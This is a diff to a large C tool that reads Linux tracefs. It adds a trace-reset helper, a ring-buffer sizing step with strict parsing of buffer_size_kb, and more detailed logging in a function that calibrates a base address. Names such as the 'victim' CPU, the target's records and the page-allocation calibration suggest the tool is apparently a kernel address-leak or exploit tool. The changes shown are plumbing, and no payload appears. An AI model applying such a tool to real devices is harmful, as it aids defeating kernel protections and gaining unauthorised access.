@@ -1009,10 +1009,20 @@ static void drain_cpu(int cpu)
         ;
     close(fd);
 }
+/* A tracefs reset needs an O_TRUNC open: the trace file's write handler is a
+ * no-op stub, and only tracing_open() performs the reset. */
+static void trace_clear(void)
+{
+    int fd = open(TR "/trace", O_WRONLY | O_TRUNC);
+
+    if (fd >= 0)
+        close(fd);
+}
+
 static void trace_start(void)
 {
     wr(TR "/tracing_on", "0");
-    wr(TR "/trace", "\n");
+    trace_clear();
     /* The victim's CPU carries the target's records; the logger's carries
      * the tool's own probes (page-type ids, base calibration). */
     drain_cpu(g_cpus.victim);
@@ -1021,6 +1031,79 @@ static void trace_start(void)
     wr(TR "/tracing_on", "1");
 }
 static void trace_stop(void) { wr(TR "/tracing_on", "0"); }
+
+/*
+ * The per-CPU ring buffers boot at one 4 KiB page and expand only when an
+ * event's enable file, buffer_size_kb, a snapshot or trace_printk is used
+ * (tracing_update_buffers()). enable_events() enables the events through the
+ * rss_stat trigger path, which does not expand them, so a cold boot (no
+ * atrace/perfetto before this run) leaves the tool recording into a page:
+ * the page churn's alloc/free records cannot coexist, and the calibration's
+ * order-1 page_alloc records are evicted. Size the buffers first.
+ */
+/* The readback is a bare decimal only when every CPU's buffer has one size
+ * and ring_buffer_expanded is set; unexpanded prints "1 (expanded: 1408)" and
+ * heterogeneous prints "X". Accept nothing but a single decimal integer. */
+static int parse_kb(const char *s, unsigned long *out)
+{
+    unsigned long v = 0;
+
+    while (*s == ' ' || *s == '\t')
+        s++;
+    if (*s < '0' || *s > '9')
+        return -1;
+    while (*s >= '0' && *s <= '9')
+    {
+        if (v > 100000000UL)
+            return -1;
+        v = v * 10 + (unsigned long)(*s - '0');
+        s++;
+    }
+    while (*s == ' ' || *s == '\t' || *s == '\n' || *s == '\r')
+        s++;
+    if (*s)
+        return -1;
+    *out = v;
+    return 0;
+}
+
+static void trace_buffer_prepare(void)
+{
+    static const char want[] = "2048";
+    char buf[64], shown[64];
+    unsigned long kb = 0;
+    ssize_t r = -1;
+    int fd, rc, parsed = 0;
+    size_t k;
+
+    rc = wr(TR "/buffer_size_kb", want);
+    fd = open(TR "/buffer_size_kb", O_RDONLY);
+    if (fd >= 0)
+    {
+        r = read(fd, buf, sizeof(buf) - 1);
+        close(fd);
+    }
+    if (r > 0)
+    {
+        buf[r] = 0;
+        parsed = parse_kb(buf, &kb) == 0;
+    }
+    else
+        buf[0] = 0;
+    for (k = 0; buf[k] && buf[k] != '\n' && k + 1 < sizeof(shown); k++)
+        shown[k] = buf[k];
+    shown[k] = 0;
+    if (parsed && kb >= 1024)
+    {
+        logf("[trace] buffer_size_kb=%lu%s\n", kb,
+             rc != 0 ? " (write refused; already expanded)" : "");
+        return;
+    }
+    logf("[!] trace: buffer_size_kb not expanded (write=%s readback=%s); "
+         "the ring may stay at one page per CPU and pairing/calibration "
+         "may find no records\n",
+         rc != 0 ? "failed" : "ok", shown[0] ? shown : "unreadable");
+}
 
 static long read_cpu(int cpu, unsigned char *buf, size_t cap)
 {
@@ -1285,7 +1368,7 @@ static int discover_page_types(unsigned char *raw)
     int d0 = -1, d1 = -1;
 
     trace_stop();
-    wr(TR "/trace", "\n");
+    trace_clear();
     for (int c = 0; c < 8; c++)
         drain_cpu(c);
     trace_start();
@@ -1633,6 +1716,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
     unsigned long long recent[64];
     unsigned long long ptrs[512];
     int hc = 0, rn = 0, made = 0, me = getpid();
+    int c = 0;
     long n;
     int d0 = -1, d1 = -1;
 
@@ -1667,7 +1751,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
         return 0;
 
     {
-        int c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+        c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
 
         for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
         {
@@ -1715,7 +1799,8 @@ static unsigned long long calibrate_base(unsigned char *raw)
                 bestc = hcnt[k];
                 best = hist[k];
             }
-        logf("[base] made=%d best=%#llx count=%llu\n", made, best, bestc);
+        logf("[base] made=%d slab_recs=%d pfns=%d best=%#llx count=%llu\n",
+             made, c, rn, best, bestc);
         return bestc >= 4 ? best : 0;
     }
 }
@@ -6094,6 +6179,7 @@ int main(int argc, char **argv)
         return 4;
     }
     logf("[+] pid=%d cpu=%d (victim)\n", getpid(), g_cpus.victim);
+    trace_buffer_prepare();
     enable_events();
     kick_rss();
     usleep(50000);
